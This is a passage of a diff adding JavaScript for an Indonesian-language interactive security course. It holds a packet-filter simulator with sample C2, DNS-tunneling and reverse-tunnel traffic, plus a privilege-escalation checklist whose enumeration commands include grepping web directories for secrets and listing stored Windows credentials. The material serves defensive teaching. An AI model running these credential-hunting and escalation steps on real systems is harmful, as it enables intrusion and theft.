+    <p><em>Pivoting</em> mengubah satu kompromi DMZ menjadi akses menyeluruh jika tidak ada pembatasan lalu lintas <em>east-west</em> dan <em>egress allowlist</em>. Zero-Trust micro-segmentation memastikan server web hanya dapat menjangkau port aplikasi spesifik (mis. PostgreSQL <code>:5432</code>) dan langsung membunyikan alert bila terjadi anomali tunneling.</p>
+    <ul>
+      <li><strong>Latihan 1:</strong> Di lab VM terisolasi, buat aturan SSH Local Forward (<code>-L</code>) ke layanan HTTP lokal lalu bandingkan perbedaannya dengan <code>-D</code> (SOCKS5) dan antarmuka <code>tun</code> di <code>ligolo-ng</code>.</li>
+      <li><strong>Latihan 2:</strong> Beralihlah ke mode <em>Zero-Trust Micro-Segmentation</em> di diagram interaktif dan tuliskan aturan firewall <em>stateless/stateful</em> ringkas (sumber, tujuan, port, aksi) untuk memblokir pivoting dari <code>10.10.20.15</code>.</li>
+      <li><strong>Latihan 3:</strong> Buat daftar periksa <em>cleanup</em> RoE 4 butir yang harus ditandatangani sebelum menutup engagement post-exploitation.</li>
+    </ul>
+  </div>
+</div><!-- /cs4d -->
+</section>
+
+<script>
+(function(){
+  /* =====================================================================
+     4.1 — Interactive Wireshark Display Filter Simulator
+     ===================================================================== */
+  var packets = [
+    { no: 1,  t: '0.000', src: '10.10.20.42',   dst: '10.10.40.10',   proto: 'DNS',    info: 'Standard query A portal.corp.local',                          tags: ['dns'],                              sev: 'normal',  note: 'Normal: Resolusi nama internal ke DNS / DC01 (10.10.40.10) sebelum akses intranet.' },
+    { no: 2,  t: '0.142', src: '10.10.20.42',   dst: '224.0.0.252',   proto: 'LLMNR',  info: 'Standard query A filesvr-bak (UDP 5355)',                     tags: ['dns','llmnr'],                      sev: 'warn',    note: 'Waspada: Query LLMNR multicast akibat salah ketik nama host — sangat rentan diracuni oleh Responder!' },
+    { no: 3,  t: '0.158', src: '10.10.20.88',   dst: '10.10.20.42',   proto: 'LLMNR',  info: 'Response A filesvr-bak -> 10.10.20.88 (Spoofed!)',            tags: ['dns','llmnr'],                      sev: 'suspect', note: 'MERAH (Responder!): Workstation biasa (10.10.20.88) membalas query multicast milik 10.10.20.42. Matikan LLMNR via GPO!' },
+    { no: 4,  t: '1.004', src: '10.10.20.88',   dst: '10.10.30.21',   proto: 'TCP',    info: '51822 -> 5432 [SYN] Seq=0 Win=64240',                         tags: ['syn','tcp.flags.syn==1'],           sev: 'suspect', note: 'MERAH (Port Scan): Flag SYN tanpa ACK ke server database PostgreSQL (5432) dari host non-aplikasi.' },
+    { no: 5,  t: '1.006', src: '10.10.20.88',   dst: '10.10.30.40',   proto: 'TCP',    info: '51823 -> 445 [SYN] Seq=0 Win=64240',                          tags: ['syn','tcp.flags.syn==1'],           sev: 'suspect', note: 'MERAH (Port Scan): Upaya SYN scan SMB port 445 menuju filesvr01. Indikasi recon lateral movement.' },
+    { no: 6,  t: '1.009', src: '10.10.20.88',   dst: '10.10.40.10',   proto: 'TCP',    info: '51824 -> 389 [SYN] Seq=0 Win=64240',                          tags: ['syn','tcp.flags.syn==1'],           sev: 'warn',    note: 'Waspada: Enumerasi LDAP (389) menuju DC01. Korelasikan dengan logon/query BloodHound di log AD.' },
+    { no: 7,  t: '2.310', src: '10.10.20.42',   dst: '10.10.30.40',   proto: 'SMB2',   info: 'Tree Connect Request \\\\filesvr01\\HR-Docs (Signed: True)',  tags: ['smb2'],                             sev: 'normal',  note: 'Normal: Akses file share sah dari workstation ke filesvr01 dengan SMB Signing aktif.' },
+    { no: 8,  t: '2.785', src: '10.10.20.88',   dst: '10.10.20.42',   proto: 'SMB2',   info: 'Negotiate Protocol Request (Signing: NOT required)',          tags: ['smb2'],                             sev: 'suspect', note: 'MERAH (Lateral / Relay): Koneksi SMB2 antar-workstation tanpa kewajiban SMB Signing! Tindak lanjut segera.' },
+    { no: 9,  t: '4.120', src: '10.10.20.15',   dst: '10.10.30.18',   proto: 'HTTP',   info: 'POST /login HTTP/1.1 (cleartext form data!)',                 tags: ['http','http.request'],              sev: 'warn',    note: 'Waspada: HTTP POST tanpa TLS ke app-srv01 — kredensial dapat disadap polos di jaringan lokal.' },
+    { no: 10, t: '5.500', src: '10.10.20.15',   dst: '198.51.100.77', proto: 'HTTP',   info: 'GET /api/v1/beacon?id=dmz01&chk=a9f3 HTTP/1.1',               tags: ['http','http.request','c2'],         sev: 'suspect', note: 'KRITIS (C2 Beacon!): Jump host DMZ (10.10.20.15) menghubungi IP eksternal mencurigakan 198.51.100.77 secara periodik.' },
+    { no: 11, t: '6.012', src: '10.10.20.15',   dst: '10.10.40.10',   proto: 'DNS',    info: 'TXT 7a91c4e28b30f11d55ab99cd0e12ff4498a1.c2.example',        tags: ['dns','c2'],                         sev: 'suspect', note: 'KRITIS (DNS Tunneling!): Subdomain hex berentropi tinggi (>35 char) menandakan eksfiltrasi atau kanal C2 lewat DNS.' },
+    { no: 12, t: '7.204', src: '10.10.20.15',   dst: '198.51.100.77', proto: 'TLSv1.3',info: 'Client Hello -> 198.51.100.77:11601 (self-signed cert)',     tags: ['c2','tls'],                         sev: 'suspect', note: 'KRITIS (Reverse Tunnel!): Port non-standar 11601 menuju 198.51.100.77 — pola klasik ligolo-ng / tunnel keluar dari DMZ!' }
+  ];
+
+  var tbody = document.getElementById('cs4a-tbody');
+  var detail = document.getElementById('cs4a-detail');
+  var countEl = document.getElementById('cs4a-count');
+  var alertEl = document.getElementById('cs4a-alert-count');
+  var filterInput = document.getElementById('cs4a-filter-input');
+  var presetWrap = document.getElementById('cs4a-presets');
+
+  function matchPacket(p, raw){
+    var q = raw.trim().toLowerCase().replace(/\s+/g, '');
+    if (!q || q === 'all') return true;
+    if (q === 'tcp.flags.syn==1') return p.tags.indexOf('syn') !== -1;
+    if (q === 'dns') return p.tags.indexOf('dns') !== -1;
+    if (q === 'smb2') return p.tags.indexOf('smb2') !== -1;
+    if (q === 'http.request') return p.tags.indexOf('http.request') !== -1;
+    if (q === 'ip.addr==198.51.100.77') return p.src === '198.51.100.77' || p.dst === '198.51.100.77';
+    var hay = (p.src + ' ' + p.dst + ' ' + p.proto + ' ' + p.info + ' ' + p.tags.join(' ')).toLowerCase();
+    var cleaned = q.replace('ip.addr==', '').replace('ip.src==', '').replace('ip.dst==', '');
+    return hay.indexOf(cleaned) !== -1;
+  }
+
+  function badgeForSev(sev){
+    var span = document.createElement('span');
+    if (sev === 'suspect') { span.className = 'cs-badge-red'; span.textContent = 'Mencurigakan'; }
+    else if (sev === 'warn') { span.className = 'cs-badge-amber'; span.textContent = 'Waspada'; }
+    else { span.className = 'cs-badge-green'; span.textContent = 'Normal'; }
+    return span;
+  }
+
+  function renderPackets(raw){
+    if (!tbody) return;
+    while (tbody.firstChild) tbody.removeChild(tbody.firstChild);
+    var shown = packets.filter(function(p){ return matchPacket(p, raw); });
+    var suspects = shown.filter(function(p){ return p.sev === 'suspect'; }).length;
+    if (countEl) countEl.textContent = shown.length + ' / ' + packets.length + ' paket';
+    if (alertEl) {
+      alertEl.textContent = suspects + ' mencurigakan';
+      alertEl.className = suspects > 0 ? 'cs-badge-red' : 'cs-badge-green';
+    }
+    if (shown.length === 0) {
+      var tr = document.createElement('tr');
+      var td = document.createElement('td');
+      td.colSpan = 7;
+      td.style.color = 'var(--text3)';
+      td.textContent = 'Tidak ada paket yang cocok dengan filter tersebut.';
+      tr.appendChild(td);
+      tbody.appendChild(tr);
+      return;
+    }
+    shown.forEach(function(p){
+      var tr = document.createElement('tr');
+      tr.style.cursor = 'pointer';
+      var vals = [String(p.no), p.t + 's', p.src, p.dst, p.proto, p.info];
+      vals.forEach(function(v, idx){
+        var td = document.createElement('td');
+        td.textContent = v;
+        if (idx === 4 && p.sev === 'suspect') td.style.color = '#fca5a5';
+        tr.appendChild(td);
+      });
+      var tdS = document.createElement('td');
+      tdS.appendChild(badgeForSev(p.sev));
+      tr.appendChild(tdS);
+      tr.addEventListener('click', function(){
+        if (detail) {
+          detail.textContent = 'Frame #' + p.no + '  [' + p.proto + ']  ' + p.src + '  ->  ' + p.dst + '  (' + p.t + 's)\n' +
+            'Info     : ' + p.info + '\n' +
+            'Analisis : ' + p.note;
+        }
+      });
+      tbody.appendChild(tr);
+    });
+  }
+
+  if (presetWrap) {
+    var presetBtns = presetWrap.querySelectorAll('.cs-pill-btn');
+    presetBtns.forEach(function(btn){
+      btn.addEventListener('click', function(){
+        presetBtns.forEach(function(b){ b.classList.remove('active'); });
+        btn.classList.add('active');
+        var f = btn.getAttribute('data-filter') || '';
+        if (filterInput) filterInput.value = f;
+        renderPackets(f);
+      });
+    });
+  }
+  if (filterInput) {
+    filterInput.addEventListener('input', function(){
+      if (presetWrap) {
+        presetWrap.querySelectorAll('.cs-pill-btn').forEach(function(b){
+          b.classList.toggle('active', (b.getAttribute('data-filter') || '') === filterInput.value.trim());
+        });
+      }
+      renderPackets(filterInput.value);
+    });
+  }
+  renderPackets('');
+
+  /* =====================================================================
+     4.2 — Interactive Linux vs Windows PrivEsc Checklist & Hardening Explorer
+     ===================================================================== */
+  var privescData = {
+    linux: [
+      {
+        id: 'lx-suid', title: 'SUID / SGID Binary Custom', risk: 'Tinggi', cls: 'cs-badge-red',
+        cmd: 'find / -perm -4000 -type f 2>/dev/null',
+        mech: 'Binary milik root dengan bit SUID dieksekusi dengan EUID=0. Jika biner tersebut memanggil perintah tanpa path absolut atau ada di GTFOBins (mis. find/python), user biasa dapat memperoleh shell root.',
+        fix: 'Cabut bit SUID yang tidak perlu (chmod u-s /path/bin), audit rutin via cron/config management, dan gunakan mount option nosuid pada partisi /tmp serta /home.',
+        det: 'auditd rule: pantau execve dengan euid=0 dari auid non-root & perubahan chmod 4xxx.'
+      },
+      {
+        id: 'lx-sudo', title: 'sudo -l & GTFOBins Wildcard', risk: 'Kritis', cls: 'cs-badge-red',
+        cmd: 'sudo -l',
+        mech: 'Izin NOPASSWD pada binary serbaguna (vim, tar, python3, env, find) memungkinkan escape ke root shell interaktif dalam 1 baris perintah.',
+        fix: 'Terapkan least privilege di /etc/sudoers, hindari wildcard (*), jangan beri akses interpreter/editor via sudo, dan gunakan skrip wrapper teraudit dengan input tervalidasi.',
+        det: 'Log /var/log/auth.log atau journald untuk eksekusi sudo pada binary berisiko.'
+      },
+      {
+        id: 'lx-cron', title: 'Writable Cron Script / Timer', risk: 'Tinggi', cls: 'cs-badge-red',
+        cmd: 'ls -la /etc/cron* /var/spool/cron/crontabs 2>/dev/null',
+        mech: 'Skrip backup/maintenance yang dijalankan root setiap menit tetapi dapat diedit user biasa (chmod 666/777) memungkinkan injeksi perintah untuk eksekusi sebagai root.',
+        fix: 'Ubah kepemilikan skrip menjadi root:root dengan permission 700/750 dan pastikan direktori induknya juga tidak writable oleh grup/user lain.',
+        det: 'FIM (AIDE/Wazuh) pada /etc/cron* dan monitoring modifikasi file skrip terjadwal.'
+      },
+      {
+        id: 'lx-cap', title: 'Linux Capabilities (cap_setuid)', risk: 'Tinggi', cls: 'cs-badge-amber',
+        cmd: 'getcap -r / 2>/dev/null',
+        mech: 'Kapabilitas seperti cap_setuid+ep pada interpreter python3 memungkinkan proses memanggil os.setuid(0) dan meluncurkan shell root tanpa bit SUID.',
+        fix: 'Hapus capability berlebih (setcap -r /usr/bin/python3.x) dan gantikan dengan izin minimal seperti cap_net_bind_service hanya jika benar-benar wajib.',
+        det: 'Scan berkala getcap dibandingkan baseline CIS Benchmark di pipeline server hardening.'
+      },
+      {
+        id: 'lx-sec', title: 'Secrets Bocor (.env / History / SSH)', risk: 'Sedang', cls: 'cs-badge-amber',
+        cmd: 'grep -rnE "PASS|SECRET|TOKEN" /var/www /opt 2>/dev/null',
+        mech: 'Password DB, token API, atau private SSH key yang tertinggal di file .env world-readable atau .bash_history menjadi batu loncatan ke akun admin.',
+        fix: 'Pindahkan rahasia ke Vault / Secret Manager, atur permission .env menjadi 600, rotasi kredensial terekspos, dan aktifkan MFA untuk SSH/bastion.',
+        det: 'Secret scanning pre-commit dan audit file permission sensitif di konfigurasi server.'
+      }
+    ],
+    windows: [
+      {
+        id: 'win-unq', title: 'Unquoted Service Path', risk: 'Tinggi', cls: 'cs-badge-amber',
+        cmd: 'wmic service get name,pathname,startmode | findstr /i /v "C:\\Windows\\\\"',
+        mech: 'Jika path service mengandung spasi tanpa tanda kutip (mis. C:\\Program Files\\Corp App\\svc.exe) DAN user bisa menulis di folder induknya, Windows akan mencoba menjalankan C:\\Program.exe terlebih dulu sebagai SYSTEM.',
+        fix: 'Bungkus seluruh ImagePath di registry HKLM\\SYSTEM\\CurrentControlSet\\Services\\<Nama> dengan tanda kutip ganda, serta kunci ACL folder agar non-admin tidak bisa menulis.',
+        det: 'Sysmon ID 1 / EDR: eksekusi biner bernama aneh di root C:\\ atau C:\\Program Files\\.'
+      },
+      {
+        id: 'win-tok', title: 'SeImpersonatePrivilege Token Abuse', risk: 'Kritis', cls: 'cs-badge-red',
+        cmd: 'whoami /priv',
+        mech: 'Akun layanan (IIS/MSSQL) yang memegang SeImpersonatePrivilege dapat menyalahgunakan trik token impersonation (mis. PrintSpoofer/GodPotato) untuk naik menjadi NT AUTHORITY\\SYSTEM.',
+        fix: 'Jalankan layanan web/DB memakai Virtual Account/gMSA berizin minimal, batasi hak layanan di Local Security Policy, dan selalu pasang patch Windows terbaru.',
+        det: 'Sysmon ID 1 & EDR alert untuk proses child cmd.exe/powershell.exe dari w3wp.exe atau sqlservr.exe.'
+      },
+      {
+        id: 'win-acl', title: 'Weak Service Binary / Registry ACL', risk: 'Kritis', cls: 'cs-badge-red',
+        cmd: 'icacls "C:\\Program Files\\CorpApp\\svc.exe"',
+        mech: 'Permission Modify/Full Control untuk grup Users/Authenticated Users pada biner service memungkinkan penggantian executable yang berjalan dengan hak SYSTEM saat service restart.',
+        fix: 'Cabut hak tulis dari non-admin menggunakan icacls (hanya SYSTEM & Administrators yang memiliki Full Control) dan audit semua service pihak ketiga secara rutin.',
+        det: 'Windows Security Event 4663 / Sysmon ID 11 pada penggantian file executable service.'
+      },
+      {
+        id: 'win-msi', title: 'AlwaysInstallElevated (GPO)', risk: 'Tinggi', cls: 'cs-badge-red',
+        cmd: 'reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated',
+        mech: 'Jika nilai HKLM dan HKCU keduanya bernilai 1, user biasa dapat menjalankan paket installer .msi buatan sendiri dan dieksekusi penuh dengan hak SYSTEM.',
+        fix: 'Set nilai AlwaysInstallElevated ke 0 (Not Configured/Disabled) di HKLM maupun HKCU melalui Group Policy agar installer hanya dapat dipasang administrator.',
+        det: 'GPO compliance audit berkala dan alert Sysmon ID 1 pada msiexec.exe dari folder %TEMP%/Downloads.'
+      },
+      {
+        id: 'win-cred', title: 'Saved Creds (cmdkey / Unattend / PS)', risk: 'Sedang', cls: 'cs-badge-amber',
+        cmd: 'cmdkey /list',
+        mech: 'Kredensial tersimpan di Credential Manager, sisa file Unattend.xml, web.config, atau ConsoleHost_history.txt sering berisi password admin polos.',
+        fix: 'Hapus file Unattend.xml pasca-provisioning, gunakan Windows LAPS untuk admin lokal, dan enkripsi rahasia aplikasi via DPAPI/Vault.',
+        det: 'Audit akses ke file sensitif (Event 4663) & larang penyimpanan password plaintext di skrip.'
+      }
+    ]
+  };
+
+  var curOS = 'linux';
+  var curId = 'lx-suid';
+  var fixedSet = {};
+  var osTabs = document.getElementById('cs4b-os-tabs');
+  var listEl = document.getElementById('cs4b-list');
+  var detEl = document.getElementById('cs4b-detail');
+  var meterEl = document.getElementById('cs4b-meter');
+  var scoreEl = document.getElementById('cs4b-score-label');
+
+  function updateScore(){
+    var items = privescData[curOS];
+    var done = items.filter(function(it){ return Boolean(fixedSet[it.id]); }).length;
+    var active = items.length - done;
+    var pct = Math.round((active / items.length) * 100);
+    if (scoreEl) scoreEl.textContent = 'Paparan Risiko: ' + pct + '% (' + active + '/' + items.length + ' aktif)';
+    if (meterEl) {
+      meterEl.style.width = pct + '%';
+      meterEl.style.background = pct >= 60 ? 'var(--coral)' : (pct >= 20 ? 'var(--amber)' : 'var(--green)');
+    }
+  }
+
+  function renderPrivDetail(item){
+    if (!detEl) return;
+    while (detEl.firstChild) detEl.removeChild(detEl.firstChild);
+
+    var hdr = document.createElement('div');
+    hdr.style.cssText = 'display:flex;justify-content:space-between;align-items:center;gap:8px;flex-wrap:wrap;margin-bottom:10px;';
+    var title = document.createElement('strong');
+    title.style.cssText = 'font-size:14px;color:var(--text);';
+    title.textContent = item.title;
+    var badge = document.createElement('span');
+    badge.className = fixedSet[item.id] ? 'cs-badge-green' : item.cls;
+    badge.textContent = fixedSet[item.id] ? 'TERKOREKSI' : 'Risiko: ' + item.risk;
+    hdr.appendChild(title);
+    hdr.appendChild(badge);
+    detEl.appendChild(hdr);
+
+    function addBlock(lbl, text, isCode){
+      var l = document.createElement('div');
+      l.style.cssText = 'font-family:IBM Plex Mono,monospace;font-size:10px;color:var(--text3);text-transform:uppercase;letter-spacing:.05em;margin:10px 0 4px;';
+      l.textContent = lbl;
+      detEl.appendChild(l);
+      if (isCode) {
+        var pre = document.createElement('div');
+        pre.className = 'cs-console';
+        pre.style.cssText = 'padding:8px 10px;font-size:11px;';
+        pre.textContent = text;
+        detEl.appendChild(pre);
+      } else {
+        var p = document.createElement('p');
+        p.style.cssText = 'font-size:12.5px;color:var(--text2);line-height:1.6;margin:0;';
+        p.textContent = text;
+        detEl.appendChild(p);
+      }
+    }
+
+    addBlock('Perintah Deteksi', item.cmd, true);
+    addBlock('Mekanisme Eksploitasi', item.mech, false);
+    addBlock('Remediasi Blue Team', item.fix, false);
+    addBlock('Deteksi / Audit Berkelanjutan', item.det, false);
+  }
+
+  function renderPrivList(){
+    if (!listEl) return;
+    while (listEl.firstChild) listEl.removeChild(listEl.firstChild);
+    var items = privescData[curOS];
+    if (!items.some(function(x){ return x.id === curId; })) curId = items[0].id;
+    items.forEach(function(it){
+      var isSel = it.id === curId;
+      var isFix = Boolean(fixedSet[it.id]);
+      var row = document.createElement('div');
+      row.style.cssText = 'display:flex;align-items:center;gap:10px;padding:10px 12px;border-radius:9px;cursor:pointer;border:1px solid ' +
+        (isSel ? 'rgba(96,165,250,0.65)' : 'var(--border)') + ';background:' +
+        (isSel ? 'rgba(96,165,250,0.1)' : 'var(--bg3)') + ';transition:all .15s;';
+
+      var chk = document.createElement('input');
+      chk.type = 'checkbox';
+      chk.checked = isFix;
+      chk.setAttribute('aria-label', 'Tandai ' + it.title + ' terkoreksi');
+      chk.style.cssText = 'accent-color:#4ade80;cursor:pointer;flex-shrink:0;';
+      chk.addEventListener('click', function(ev){
+        ev.stopPropagation();
+        fixedSet[it.id] = chk.checked;
+        renderPrivList();
+        updateScore();
+      });
+
+      var txtWrap = document.createElement('div');
+      txtWrap.style.cssText = 'flex:1;min-width:0;';
+      var nm = document.createElement('div');
+      nm.style.cssText = 'font-size:12.5px;font-weight:500;color:' + (isFix ? 'var(--text3)' : 'var(--text)') + ';' + (isFix ? 'text-decoration:line-through;' : '');
+      nm.textContent = it.title;
+      txtWrap.appendChild(nm);
+
+      var bdg = document.createElement('span');
+      bdg.className = isFix ? 'cs-badge-green' : it.cls;
+      bdg.textContent = isFix ? 'Fixed' : it.risk;
+
+      row.appendChild(chk);
+      row.appendChild(txtWrap);
+      row.appendChild(bdg);
+      row.addEventListener('click', function(){
+        curId = it.id;
+        renderPrivList();
+      });
+      listEl.appendChild(row);
+      if (isSel) renderPrivDetail(it);
+    });
+    updateScore();
+  }
+
+  if (osTabs) {
+    var tabBtns = osTabs.querySelectorAll('.cs-pill-btn');
+    tabBtns.forEach(function(b){
+      b.addEventListener('click', function(){
+        tabBtns.forEach(function(x){ x.classList.remove('active'); });
+        b.classList.add('active');
+        curOS = b.getAttribute('data-os') || 'linux';
+        renderPrivList();
+      });
+    });
+  }
+  renderPrivList();
+
+  /* =====================================================================
+     4.3 — Interactive BloodHound-Style AD Attack Path SVG
+     ===================================================================== */
+  var adState = { gmsa: false, pu: false, adcs: false };
+  var adCtrlWrap = document.getElementById('cs4c-controls');
+
+  function setPathStyle(ids, blocked){
+    var color = blocked ? '#4ade80' : '#f87171';
+    var op = blocked ? '0.35' : '1';
+    var dash = blocked ? 'none' : '6 4';
+    ids.forEach(function(id){
+      var el = document.getElementById(id);
+      if (el) {
+        el.setAttribute('stroke', color);
+        el.setAttribute('stroke-dasharray', dash);
+        el.setAttribute('opacity', op);
+      }
+    });
+  }
+
+  function updateAD(){
+    var activePaths = (adState.gmsa ? 0 : 1) + (adState.pu ? 0 : 1) + (adState.adcs ? 0 : 1);
+
+    setPathStyle(['cs4c-eA1','cs4c-eA2','cs4c-eA3'], adState.gmsa);
+    setPathStyle(['cs4c-eB1','cs4c-eB2','cs4c-eB3'], adState.pu);
+    setPathStyle(['cs4c-eC1','cs4c-eC2','cs4c-eC3'], adState.adcs);
+
+    var lanes = [
+      { on: adState.gmsa, blk: 'cs4c-blkA', lbl: 'cs4c-txtA', r1: 'cs4c-rA1', r2: 'cs4c-rA2', openTxt: 'TGS RC4', shutTxt: 'AES gMSA' },
+      { on: adState.pu,   blk: 'cs4c-blkB', lbl: 'cs4c-txtB', r1: 'cs4c-rB1', r2: 'cs4c-rB2', openTxt: 'PtH/NTLM', shutTxt: 'NO NTLM' },
+      { on: adState.adcs, blk: 'cs4c-blkC', lbl: 'cs4c-txtC', r1: 'cs4c-rC1', r2: 'cs4c-rC2', openTxt: 'ESC1 SAN', shutTxt: 'LOCKED' }
+    ];
+    lanes.forEach(function(ln){
+      var b = document.getElementById(ln.blk);
+      var t = document.getElementById(ln.lbl);
+      var r1 = document.getElementById(ln.r1);
+      var r2 = document.getElementById(ln.r2);
+      if (b) b.setAttribute('opacity', ln.on ? '1' : '0');
+      if (t) {
+        t.textContent = ln.on ? ln.shutTxt : ln.openTxt;
+        t.setAttribute('fill', ln.on ? '#86efac' : '#fca5a5');
+      }
+      if (r1) r1.setAttribute('stroke', ln.on ? 'rgba(74,222,128,0.55)' : 'rgba(248,113,113,0.6)');
+      if (r2) r2.setAttribute('stroke', ln.on ? 'rgba(74,222,128,0.55)' : 'rgba(248,113,113,0.6)');
+    });
+
+    var rDA = document.getElementById('cs4c-rDA');
+    var daTag = document.getElementById('cs4c-daTag');
+    var badge = document.getElementById('cs4c-status-badge');
+    var meter = document.getElementById('cs4c-meter');
+    var con = document.getElementById('cs4c-console');
+    var pct = Math.round((activePaths / 3) * 100);
+
+    if (meter) {
+      meter.style.width = pct + '%';
+      meter.style.background = activePaths === 0 ? 'var(--green)' : (activePaths === 1 ? 'var(--amber)' : 'var(--coral)');
+    }
+    if (activePaths === 0) {
+      if (rDA) { rDA.setAttribute('stroke', '#4ade80'); rDA.setAttribute('fill', '#102218'); }
+      if (daTag) { daTag.textContent = 'PROTECTED'; daTag.setAttribute('fill', '#86efac'); }
+      if (badge) { badge.className = 'cs-badge-green'; badge.textContent = 'TERKENDALI · 0/3 Jalur Aktif'; }
+      if (con) con.textContent = 'Status: TERKENDALI (0/3 jalur langsung aktif). gMSA + AES-256 memutus Kerberoasting, Protected Users memutus PtH/cache Tier 0, dan penguncian AD CS ESC1 + Tiering mencegah pemalsuan sertifikat Domain Admin.';
+    } else {
+      var isHigh = activePaths >= 2;
+      if (rDA) { rDA.setAttribute('stroke', isHigh ? '#f87171' : '#f59e0b'); rDA.setAttribute('fill', isHigh ? '#231215' : '#241c10'); }
+      if (daTag) { daTag.textContent = isHigh ? 'EXPOSED' : 'AT RISK'; daTag.setAttribute('fill', isHigh ? '#fca5a5' : '#fde68a'); }
+      if (badge) {
+        badge.className = isHigh ? 'cs-badge-red' : 'cs-badge-amber';
+        badge.textContent = (isHigh ? 'KRITIS' : 'RISIKO') + ' · ' + activePaths + '/3 Jalur Aktif';
+      }
+      var openNames = [];
+      if (!adState.gmsa) openNames.push('Kerberoasting (svc_erp RC4)');
+      if (!adState.pu) openNames.push('Pass-the-Hash (wks-014 -> adm-tier0)');
+      if (!adState.adcs) openNames.push('AD CS ESC1 (CA01 forged cert)');
+      if (con) con.textContent = 'Jalur masih terbuka (' + activePaths + '/3): ' + openNames.join(' | ') + '. Selama masih ada 1 jalur tersisa, penyerang tetap dapat mencapai DC01 / Domain Admin!';
+    }
+  }
+
+  if (adCtrlWrap) {
+    var adBtns = adCtrlWrap.querySelectorAll('.cs-pill-btn');
+    adBtns.forEach(function(btn){
+      btn.addEventListener('click', function(){
+        var k = btn.getAttribute('data-ctrl');
+        adState[k] = !adState[k];
+        btn.classList.toggle('active', adState[k]);
+        btn.setAttribute('aria-pressed', adState[k] ? 'true' : 'false');
+        var label = btn.textContent.replace(/^[○●]\s*/, '');
+        btn.textContent = (adState[k] ? '● ' : '○ ') + label;
+        updateAD();
+      });
+    });
+  }
+  updateAD();
+
+  /* =====================================================================
+     4.4 — Interactive Pivoting Tunnel vs Micro-Segmentation SVG
+     ===================================================================== */
+  var pivWrap = document.getElementById('cs4d-mode-btns');
+
+  function setPivMode(mode){
+    var isMicro = mode === 'micro';
+    var badge = document.getElementById('cs4d-badge');
+    var meter = document.getElementById('cs4d-meter');
+    var con = document.getElementById('cs4d-console');
+
+    var fw1 = document.getElementById('cs4d-fw1-bar');
+    var fw2 = document.getElementById('cs4d-fw2-bar');
+    if (fw1) { fw1.setAttribute('fill', isMicro ? '#113022' : '#3f1d24'); fw1.setAttribute('stroke', isMicro ? '#4ade80' : '#f87171'); }
+    if (fw2) { fw2.setAttribute('fill', isMicro ? '#113022' : '#3f1d24'); fw2.setAttribute('stroke', isMicro ? '#4ade80' : '#f87171'); }
+
+    var fTun = document.getElementById('cs4d-fTun');
+    var fTunP = document.getElementById('cs4d-fTun-pill');
+    var fTunT = document.getElementById('cs4d-fTun-txt');
+    var fDB = document.getElementById('cs4d-fDB');
+    var fDBP = document.getElementById('cs4d-fDB-pill');
+    var fDBT = document.getElementById('cs4d-fDB-txt');
+    var fFS = document.getElementById('cs4d-fFS');
+    var fFSP = document.getElementById('cs4d-fFS-pill');
+    var fFST = document.getElementById('cs4d-fFS-txt');
+    var fDC = document.getElementById('cs4d-fDC');
+    var fDCP = document.getElementById('cs4d-fDC-pill');
+    var fDCT = document.getElementById('cs4d-fDC-txt');
+
+    var blkTun = document.getElementById('cs4d-blk-tun');
+    var blkFS = document.getElementById('cs4d-blk-fs');
+    var blkDC = document.getElementById('cs4d-blk-dc');
+
+    var dbBox = document.getElementById('cs4d-db-box');
+    var fsBox = document.getElementById('cs4d-fs-box');
+    var dcBox = document.getElementById('cs4d-dc-box');
+    var dbSub = document.getElementById('cs4d-db-sub');
+    var fsSub = document.getElementById('cs4d-fs-sub');
+    var dcSub = document.getElementById('cs4d-dc-sub');
+
+    if (isMicro) {
+      if (fTun) { fTun.setAttribute('stroke', '#4ade80'); fTun.setAttribute('opacity', '0.35'); fTun.setAttribute('stroke-dasharray', 'none'); }
+      if (fTunP) { fTunP.setAttribute('fill', '#102218'); fTunP.setAttribute('stroke', 'rgba(74,222,128,0.5)'); }
+      if (fTunT) { fTunT.textContent = 'BLOCK EGRESS'; fTunT.setAttribute('fill', '#86efac'); }
+      if (fDB) { fDB.setAttribute('stroke', '#2dd4bf'); fDB.setAttribute('opacity', '1'); fDB.setAttribute('stroke-dasharray', 'none'); }
+      if (fDBP) { fDBP.setAttribute('fill', '#101f24'); fDBP.setAttribute('stroke', 'rgba(45,212,191,0.55)'); }
+      if (fDBT) { fDBT.textContent = 'ALLOW :5432'; fDBT.setAttribute('fill', '#99f6e4'); }
+      if (fFS) { fFS.setAttribute('stroke', '#4ade80'); fFS.setAttribute('opacity', '0.3'); fFS.setAttribute('stroke-dasharray', 'none'); }
+      if (fFSP) { fFSP.setAttribute('fill', '#102218'); fFSP.setAttribute('stroke', 'rgba(74,222,128,0.5)'); }
+      if (fFST) { fFST.textContent = 'DENY :445/:22'; fFST.setAttribute('fill', '#86efac'); }
+      if (fDC) { fDC.setAttribute('stroke', '#4ade80'); fDC.setAttribute('opacity', '0.3'); fDC.setAttribute('stroke-dasharray', 'none'); }
+      if (fDCP) { fDCP.setAttribute('fill', '#102218'); fDCP.setAttribute('stroke', 'rgba(74,222,128,0.5)'); }
+      if (fDCT) { fDCT.textContent = 'DENY :389/:3389'; fDCT.setAttribute('fill', '#86efac'); }
+
+      if (blkTun) blkTun.setAttribute('opacity', '1');
+      if (blkFS) blkFS.setAttribute('opacity', '1');
+      if (blkDC) blkDC.setAttribute('opacity', '1');
+
+      if (dbBox) { dbBox.setAttribute('fill', '#101f24'); dbBox.setAttribute('stroke', '#2dd4bf'); }
+      if (fsBox) { fsBox.setAttribute('fill', '#102218'); fsBox.setAttribute('stroke', '#4ade80'); }
+      if (dcBox) { dcBox.setAttribute('fill', '#102218'); dcBox.setAttribute('stroke', '#4ade80'); }
+      if (dbSub) { dbSub.textContent = 'SCOPED (APP ONLY)'; dbSub.setAttribute('fill', '#99f6e4'); }
+      if (fsSub) { fsSub.textContent = 'TERISOLASI'; fsSub.setAttribute('fill', '#86efac'); }
+      if (dcSub) { dcSub.textContent = 'TERISOLASI (TIER 0)'; dcSub.setAttribute('fill', '#86efac'); }
+
+      if (badge) { badge.className = 'cs-badge-green'; badge.textContent = 'BLAST RADIUS: 15% (TERKURUNG)'; }
+      if (meter) { meter.style.width = '15%'; meter.style.background = 'var(--green)'; }
+      if (con) con.textContent = 'Mode Zero-Trust Micro-Segmentation: FW-1 memutus reverse tunnel ke 198.51.100.77 (:11601) via egress allowlist. FW-2 hanya mengizinkan web-dmz01 mengakses db-prod01 port :5432 dan memblokir :445, :22, :389, serta :3389 ke VLAN internal & Tier 0.';
+    } else {
